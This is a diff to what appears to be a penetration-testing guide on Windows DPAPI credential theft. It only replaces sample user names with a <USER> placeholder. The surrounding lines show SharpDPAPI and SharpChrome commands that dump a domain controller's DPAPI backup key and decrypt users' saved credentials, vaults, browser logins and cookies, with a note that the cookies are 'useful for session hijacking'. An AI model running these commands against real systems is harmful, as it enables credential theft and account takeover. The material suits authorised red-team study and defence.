@@ -100,7 +100,7 @@ Use the decrypted master-key mapping (or `/pvk:`) to decrypt the stored credenti
 SharpDPAPI.exe credentials {GUID1}:SHA1 {GUID2}:SHA1
 
 # Or point at a target Credentials folder and decrypt with the domain backup key
-SharpDPAPI.exe credentials /target:C:\Users\bob\AppData\Local\Microsoft\Credentials\ /pvk:backupkey.pvk
+SharpDPAPI.exe credentials /target:C:\Users\<USER>\AppData\Local\Microsoft\Credentials\ /pvk:backupkey.pvk
 
 # Decrypt Credential Vault entries
 SharpDPAPI.exe vaults /pvk:backupkey.pvk
@@ -128,7 +128,7 @@ SharpChrome decrypts Chrome/Edge logins and cookies. Modern Chromium uses an App
 SharpChrome.exe logins /unprotect
 
 # Decrypt cookies (useful for session hijacking) in a target folder
-SharpChrome.exe cookies /target:"C:\Users\bob\AppData\Local\Google\Chrome\User Data\Default\Network\Cookies" /pvk:backupkey.pvk
+SharpChrome.exe cookies /target:"C:\Users\<USER>\AppData\Local\Google\Chrome\User Data\Default\Network\Cookies" /pvk:backupkey.pvk
 
 # Resolve the AES state key explicitly
 SharpChrome.exe statekeys /unprotect
@@ -146,7 +146,7 @@ SharpDPAPI.exe backupkey /server:dc01.corp.local /file:backupkey.pvk
 Then decrypt any user's master keys offline with it:
 
 ```powershell
-SharpDPAPI.exe masterkeys /pvk:backupkey.pvk /target:C:\Users\alice\AppData\Roaming\Microsoft\Protect\
+SharpDPAPI.exe masterkeys /pvk:backupkey.pvk /target:C:\Users\<USER>\AppData\Roaming\Microsoft\Protect\
 ```
 
 ### 7. Remote / Linux-based triage (Impacket / DonPAPI)
